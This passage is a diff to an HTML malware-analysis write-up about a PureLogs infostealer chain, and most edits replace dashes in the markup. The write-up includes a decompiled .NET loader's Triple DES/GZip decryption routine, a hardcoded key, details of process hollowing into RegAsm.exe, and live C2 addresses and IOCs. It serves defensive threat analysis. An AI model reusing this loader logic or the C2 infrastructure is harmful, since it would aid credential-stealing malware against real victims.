-  <p>Mapping these to the parameters shows that persistence–related flags (positions 2, 8, and 14) are empty ('') or unset, skipping those actions during runtime. This deliberate modularity allows attackers to customize per campaign–e.g., enabling persistence only on high–value targets to minimize detection risk–while always executing the core injection into RegAsm.exe (via \uE078.\uE000). This explains why detonations may show RegAsm activity and C2 attempts but no registry/tasks or file drops. In emulation, setting these flags to '1' forces the behaviors, as demonstrated in lab scripts.</p>
+  <p>Mapping these to the parameters shows that persistence-related flags (positions 2, 8, and 14) are empty ('') or unset, skipping those actions during runtime. This deliberate modularity allows attackers to customize per campaign—e.g., enabling persistence only on high-value targets to minimize detection risk—while always executing the core injection into RegAsm.exe (via \uE078.\uE000). This explains why detonations may show RegAsm activity and C2 attempts but no registry/tasks or file drops. In emulation, setting these flags to '1' forces the behaviors, as demonstrated in lab scripts.</p>
 </div>
 
-<h3 id="40–chainsexe"><strong>40 Chains.exe</strong></h3>
-<p>The decoded PE extracted from <code class="inline–code">40chains.txt</code> (a reversed Base64 binary) is a C# .NET executable functioning as a heavily obfuscated loader stub, consistent with PureLogs–style stealer delivery mechanisms. The assembly uses mangled namespaces and class names (e.g., <code class="inline–code">UslchUVQTZa3l6lTn8.y21jJKqD7qpoAKGOSS</code>) and stores its core payload in encrypted embedded resources.</p>
+<h3 id="40-chainsexe"><strong>40 Chains.exe</strong></h3>
+<p>The decoded PE extracted from <code class="inline-code">40chains.txt</code> (a reversed Base64 binary) is a C# .NET executable functioning as a heavily obfuscated loader stub, consistent with PureLogs-style stealer delivery mechanisms. The assembly uses mangled namespaces and class names (e.g., <code class="inline-code">UslchUVQTZa3l6lTn8.y21jJKqD7qpoAKGOSS</code>) and stores its core payload in encrypted embedded resources.</p>
 <p>Decompilation in dnSpy shows a minimal entry point whose sole purpose is to decrypt, decompress, and execute an embedded secondary assembly entirely in memory. This design enables fileless runtime execution and defers all malicious functionality to later stages in the execution chain.</p>
 
-<h4 id="entry–point–main">Entry Point: <code class="inline–code">Main()</code></h4>
+<h4 id="entry-point-main">Entry Point: <code class="inline-code">Main()</code></h4>
 <figure class="figure">
   <img src="./assets/main.png" alt="main">
   <figcaption>main</figcaption>
 </figure>
-<p>The <code class="inline–code">Main()</code> method serves as a thin wrapper, immediately delegating execution to the obfuscated <code class="inline–code">V3uORs10J()</code> method within <code class="inline–code">y21jJKqD7qpoAKGOSS</code>. This method is responsible for initializing the runtime environment and loading the decrypted payload. Observed behavior is consistent with configuration parsing (including encrypted C2 data and build identifiers), evasion checks, and preparation for data theft and exfiltration handled by the loaded assembly.</p>
+<p>The <code class="inline-code">Main()</code> method serves as a thin wrapper, immediately delegating execution to the obfuscated <code class="inline-code">V3uORs10J()</code> method within <code class="inline-code">y21jJKqD7qpoAKGOSS</code>. This method is responsible for initializing the runtime environment and loading the decrypted payload. Observed behavior is consistent with configuration parsing (including encrypted C2 data and build identifiers), evasion checks, and preparation for data theft and exfiltration handled by the loaded assembly.</p>
 <figure class="figure">
   <img src="./assets/V3uORs10J.png" alt="V3uORs10J">
   <figcaption>V3uORs10J</figcaption>
 </figure>
-<p>Within <code class="inline–code">V3uORs10J()</code>:</p>
+<p>Within <code class="inline-code">V3uORs10J()</code>:</p>
 <ul>
   <li>The decrypted assembly is reflectively loaded into memory.</li>
-  <li>A mangled entry method (<code class="inline–code">bW4D8s5Ms</code>) is invoked dynamically, transferring execution to the core stealer logic.</li>
+  <li>A mangled entry method (<code class="inline-code">bW4D8s5Ms</code>) is invoked dynamically, transferring execution to the core stealer logic.</li>
 </ul>
 
-<h4 id="resource–decryption–tftpwytkx–and–owajozml5">Resource Decryption: <code class="inline–code">TFTpwytKX()</code> and <code class="inline–code">oWAJoZmL5()</code></h4>
+<h4 id="resource-decryption-tftpwytkx-and-owajozml5">Resource Decryption: <code class="inline-code">TFTpwytKX()</code> and <code class="inline-code">oWAJoZmL5()</code></h4>
 <pre><code>internal static byte[] TFTpwytKX()
 {
     return y21jJKqD7qpoAKGOSS.oWAJoZmL5(
@@ -516,8 +516,8 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
 {
     using (TripleDESCryptoServiceProvider des = new TripleDESCryptoServiceProvider())
     {
-        des.Key = key; // Base64–decoded hardcoded key
-        des.IV  = iv;  // Base64–decoded hardcoded IV
+        des.Key = key; // Base64-decoded hardcoded key
+        des.IV  = iv;  // Base64-decoded hardcoded IV
 
         using (MemoryStream ms = new MemoryStream())
         using (CryptoStream cs = new CryptoStream(ms, des.CreateDecryptor(), CryptoStreamMode.Write))
@@ -535,24 +535,24 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
 }
 
 </code></pre>
-<p>This routine decrypts an embedded resource (<code class="inline–code">Nijgnk.Wwlqw</code>) using Triple DES in CBC mode with PKCS7 padding, followed by GZip decompression to recover the core stealer assembly. The use of hardcoded cryptographic material and layered decoding provides basic anti–static–analysis protection while keeping runtime execution lightweight.</p>
-<p>While this stub does not itself perform process injection, it enables the subsequent execution stages that ultimately lead to RegAsm.exe–based process hollowing and credential theft activity observed later in the infection chain.</p>
+<p>This routine decrypts an embedded resource (<code class="inline-code">Nijgnk.Wwlqw</code>) using Triple DES in CBC mode with PKCS7 padding, followed by GZip decompression to recover the core stealer assembly. The use of hardcoded cryptographic material and layered decoding provides basic anti-static-analysis protection while keeping runtime execution lightweight.</p>
+<p>While this stub does not itself perform process injection, it enables the subsequent execution stages that ultimately lead to RegAsm.exe-based process hollowing and credential theft activity observed later in the infection chain.</p>
 
 <hr />
-<h2 id="payload–execution–dynamicmemory–analysis–some–osint"><strong>Payload execution, dynamic/memory analysis (+ some OSINT)</strong></h2>
+<h2 id="payload-execution-dynamicmemory-analysis-some-osint"><strong>Payload execution, dynamic/memory analysis (+ some OSINT)</strong></h2>
 <p><strong>Execution</strong></p>
 <p>Although the URL serving the PNG malicious PNG file is no longer up, I was able to recover the sample and craft a PowerShell script that resembles the flow of the original attack chain.</p>
 <figure class="figure">
   <img src="./assets/PowerShell.png" alt="PowerShell">
   <figcaption>PowerShell</figcaption>
 </figure>
-<p>Following the execution of this script, an instance of <code class="inline–code">RegAsm.exe</code> was spawned and a <code class="inline–code">SYN</code> was sent to <code class="inline–code">38.49.210.241:22100</code></p>
+<p>Following the execution of this script, an instance of <code class="inline-code">RegAsm.exe</code> was spawned and a <code class="inline-code">SYN</code> was sent to <code class="inline-code">38.49.210.241:22100</code></p>
 <figure class="figure">
   <img src="./assets/procexp.png" alt="procexp">
   <figcaption>procexp</figcaption>
 </figure>
 <p><strong>Forensics</strong></p>
-<p>Memory forensics (malfind and procsentinel plugins) on a memory dump taken from the test host clearly indicate a <code class="inline–code">MZ</code> header on <code class="inline–code">RegAsm.exe</code>, which has a <code class="inline–code">PAGE_EXECUTE_READWRITE</code> protection mask</p>
+<p>Memory forensics (malfind and procsentinel plugins) on a memory dump taken from the test host clearly indicate a <code class="inline-code">MZ</code> header on <code class="inline-code">RegAsm.exe</code>, which has a <code class="inline-code">PAGE_EXECUTE_READWRITE</code> protection mask</p>
 <figure class="figure">
   <img src="./assets/malfind.png" alt="malfind">
   <figcaption>malfind</figcaption>
@@ -567,7 +567,7 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
   <figcaption>malfind2</figcaption>
 </figure>
 <p><strong>Indicators OSINT</strong></p>
-<p>The IP address 38.49.210[.]241 is flagged for comuniacting woth various maliicous files, may of which are <code class="inline–code">docx</code> files of <code class="inline–code">VBS</code> files masqurading as PDFs</p>
+<p>The IP address 38.49.210[.]241 is flagged for comuniacting woth various maliicous files, may of which are <code class="inline-code">docx</code> files of <code class="inline-code">VBS</code> files masqurading as PDFs</p>
 <figure class="figure">
   <img src="./assets/38.49.210.241.png" alt="38.49.210.241">
   <figcaption>38.49.210.241</figcaption>
@@ -582,38 +582,38 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
   <figcaption>gram</figcaption>
 </figure>
 <figure class="figure">
-  <img src="./assets/172.245.155.106–dahbord.png" alt="172.245.155.106–dahbord">
-  <figcaption>172.245.155.106–dahbord</figcaption>
+  <img src="./assets/172.245.155.106-dahbord.png" alt="172.245.155.106-dahbord">
+  <figcaption>172.245.155.106-dahbord</figcaption>
 </figure>
-<p><strong>Malware family association – PureLogs Stealer:</strong></p>
-<p>Several indicators confidently associate this malware with PureLogs Stealer, a .NET–based infostealer known for credential theft and modular design.</p>
-<p>The decoded PE from 40chains.txt exhibits hallmark PureLogs traits: Triple DES decryption with hardcoded keys/IVs (e.g., <code class="inline–code">UKjalDtSSJzn12Me/wg1Rg==</code>), GZip decompression of embedded resources, and reflective loading via Assembly.Load followed by obfuscated method invocation (e.g., <code class="inline–code">bW4D8s5Ms</code>).</p>
-<p>Runtime behaviors align with PureLogs reports, including in–memory execution within injected processes like RegAsm.exe, anti–VM checks, and C2 beaconing for exfil. The stub's mangled namespaces (e.g., <code class="inline–code">y21jJKqD7qpoAKGOSS</code>) and thin <code class="inline–code">Main()</code> wrapper mirror analyzed variants, often packed with .NET Reactor for evasion.</p>
+<p><strong>Malware family association - PureLogs Stealer:</strong></p>
+<p>Several indicators confidently associate this malware with PureLogs Stealer, a .NET-based infostealer known for credential theft and modular design.</p>
+<p>The decoded PE from 40chains.txt exhibits hallmark PureLogs traits: Triple DES decryption with hardcoded keys/IVs (e.g., <code class="inline-code">UKjalDtSSJzn12Me/wg1Rg==</code>), GZip decompression of embedded resources, and reflective loading via Assembly.Load followed by obfuscated method invocation (e.g., <code class="inline-code">bW4D8s5Ms</code>).</p>
+<p>Runtime behaviors align with PureLogs reports, including in-memory execution within injected processes like RegAsm.exe, anti-VM checks, and C2 beaconing for exfil. The stub's mangled namespaces (e.g., <code class="inline-code">y21jJKqD7qpoAKGOSS</code>) and thin <code class="inline-code">Main()</code> wrapper mirror analyzed variants, often packed with .NET Reactor for evasion.</p>
 <p>The layered delivery (VBS → PS → PNG loader → stealer) matches phishing campaigns distributing PureLogs.</p>
 <p>For more details, see:</p>
 <ul>
-  <li><a href="https://flashpoint.io/blog/purelogs–low–cost–infostealer–high–impact–threat/" target="_blank" rel="noopener">Flashpoint's analysis</a></li>
-  <li><a href="https://www.bluevoyant.com/blog/from–grimresource–to–purelogs–stealer?page=1&amp;referrer=grok.com" target="_blank" rel="noopener">BlueVoyant's report on similar chains</a></li>
+  <li><a href="https://flashpoint.io/blog/purelogs-low-cost-infostealer-high-impact-threat/" target="_blank" rel="noopener">Flashpoint's analysis</a></li>
+  <li><a href="https://www.bluevoyant.com/blog/from-grimresource-to-purelogs-stealer?page=1&amp;referrer=grok.com" target="_blank" rel="noopener">BlueVoyant's report on similar chains</a></li>
 </ul>
 
 <hr />
-<h2 id="key–takeaways"><strong>Key Takeaways</strong></h2>
+<h2 id="key-takeaways"><strong>Key Takeaways</strong></h2>
 <ul>
   <li><strong>Modern malware favors layered loaders over single payloads</strong><br>
     This sample demonstrates a clear trend: VBScript → PowerShell → steganographic container → reflective .NET loader → external payload → process hollowing. Each layer is simple on its own, but together they significantly complicate detection and analysis.</li>
   <li><strong>“Legitimate” infrastructure is still effective camouflage</strong><br>
     Hosting payloads on Archive.org, abusing PNG containers, and injecting into RegAsm.exe are not novel techniques, but they remain effective. Defenders should treat trusted binaries and platforms as potential abuse vectors, not implicit indicators of safety.</li>
   <li><strong>Modularity enables attacker flexibility and evasion</strong><br>
-    The flag–driven design of the <code class="inline–code">VAI</code> method allows operators to selectively enable persistence, escalation, or sandbox evasion per campaign or per victim. This explains why some detonations show aggressive persistence while others remain memory–only.</li>
+    The flag-driven design of the <code class="inline-code">VAI</code> method allows operators to selectively enable persistence, escalation, or sandbox evasion per campaign or per victim. This explains why some detonations show aggressive persistence while others remain memory-only.</li>
   <li><strong>Memory forensics is no longer optional</strong><br>
-    No meaningful artifacts were written to disk beyond transient loader stages. Without memory analysis, RegAsm.exe injection and in–memory payload execution would have been easy to miss. This reinforces the need for memory–aware detection and response workflows.</li>
+    No meaningful artifacts were written to disk beyond transient loader stages. Without memory analysis, RegAsm.exe injection and in-memory payload execution would have been easy to miss. This reinforces the need for memory-aware detection and response workflows.</li>
   <li><strong>Small loaders often hide the most important logic</strong><br>
-    The VBScript itself does very little directly – its entire purpose is to stage execution. The real behavior only becomes visible once the .NET loaders and their parameters are understood. Skipping “boring” loader code risks missing the bigger picture.</li>
+    The VBScript itself does very little directly - its entire purpose is to stage execution. The real behavior only becomes visible once the .NET loaders and their parameters are understood. Skipping “boring” loader code risks missing the bigger picture.</li>
 </ul>
 
 <hr />
 <h2 id="iocs"><strong>IOCs</strong></h2>
-<div class="table–container">
+<div class="table-container">
 <table>
   <thead>
     <tr>
@@ -671,20 +671,20 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
 </div>
 
 <footer>
-  <p>&copy; 2025 Tracepoint – Created by Itamar Hällström</p>
-  <div class="social–links" style="margin–top: 1rem;">
+  <p>&copy; 2025 Tracepoint — Created by Itamar Hällström</p>
+  <div class="social-links" style="margin-top: 1rem;">
     <a href="https://github.com/itamarhall" target="_blank" rel="noopener" style="margin: 0 1rem;">GitHub</a>
     <a href="https://www.linkedin.com/in/itamarhallstr/" target="_blank" rel="noopener" style="margin: 0 1rem;">LinkedIn</a>
     <a href="mailto:itamarhallstr@gmail.com" style="margin: 0 1rem;">Email</a>
   </div>
 </footer>
 </div>
-<div id="lightbox" class="lightbox" aria–hidden="true">
-  <button class="btn close" aria–label="Close">×</button>
-  <button class="btn prev" aria–label="Previous">❮</button>
-  <img id="lb–img" alt="">
-  <div id="lb–cap" class="caption"></div>
-  <button class="btn next" aria–label="Next">❯</button>
+<div id="lightbox" class="lightbox" aria-hidden="true">
+  <button class="btn close" aria-label="Close">×</button>
+  <button class="btn prev" aria-label="Previous">❮</button>
+  <img id="lb-img" alt="">
+  <div id="lb-cap" class="caption"></div>
+  <button class="btn next" aria-label="Next">❯</button>
 </div>
 <script>
 
@@ -692,8 +692,8 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
   const figs = Array.from(document.querySelectorAll('.figure'));
   const imgs = figs.map(f => f.querySelector('img')).filter(Boolean);
   const lb   = document.getElementById('lightbox');
-  const lbi  = document.getElementById('lb–img');
-  const lbc  = document.getElementById('lb–cap');
+  const lbi  = document.getElementById('lb-img');
+  const lbc  = document.getElementById('lb-cap');
   const btnPrev = lb.querySelector('.prev');
   const btnNext = lb.querySelector('.next');
   const btnClose= lb.querySelector('.close');
@@ -706,17 +706,17 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
     const capEl = figs[i].querySelector('figcaption');
     lbc.textContent = capEl ? capEl.textContent : '';
     lb.classList.add('show');
-    lb.setAttribute('aria–hidden','false');
+    lb.setAttribute('aria-hidden','false');
   };
   const close = () => {
     lb.classList.remove('show');
-    lb.setAttribute('aria–hidden','true');
+    lb.setAttribute('aria-hidden','true');
     setTimeout(() => { lbi.removeAttribute('src'); }, 200);
   };
   imgs.forEach((img, idx) => {
     img.addEventListener('click', () => show(idx));
   });
-  btnPrev.addEventListener('click', (e) => { e.stopPropagation(); show(i–1); });
+  btnPrev.addEventListener('click', (e) => { e.stopPropagation(); show(i-1); });
   btnNext.addEventListener('click', (e) => { e.stopPropagation(); show(i+1); });
   btnClose.addEventListener('click', (e) => { e.stopPropagation(); close(); });
   lb.addEventListener('click', (e) => { if (e.target === lb) close(); });
@@ -724,7 +724,7 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
     if (!lb.classList.contains('show')) return;
     if (e.key === 'Escape') close();
     if (e.key === 'ArrowRight') show(i+1);
-    if (e.key === 'ArrowLeft')  show(i–1);
+    if (e.key === 'ArrowLeft')  show(i-1);
   });
 })();
 
